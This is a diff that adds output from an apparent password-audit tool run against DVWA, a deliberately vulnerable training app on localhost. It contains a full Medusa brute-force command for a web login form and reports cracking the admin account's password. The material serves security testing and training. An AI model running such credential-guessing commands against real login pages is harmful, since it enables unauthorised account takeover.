@@ -1,0 +1,8 @@
+========================================================================
+Scenario : DVWA Web Form Audit (VULNERABLE)
+Attempts : 2 | Findings: 1 | Blocked: 0 | Time: 0.063s
+------------------------------------------------------------------------
+# Medusa equivalent: medusa -h 127.0.0.1 -n 64654 -u admin -P wordlists/passwords.txt -M http -m DIR:/login.php -m FORM:"username=^USER^&password=^PASS^&Login=Login" -m DENY-SIGNAL:"Login failed"
+[TRY] HTTP 200 User: admin | Pass: 123456 -> Login failed
+[SUCCESS] ACCOUNT FOUND: [http] Host: 127.0.0.1:64654 User: admin Password: password (HTTP 302 -> /index.php)
+========================================================================
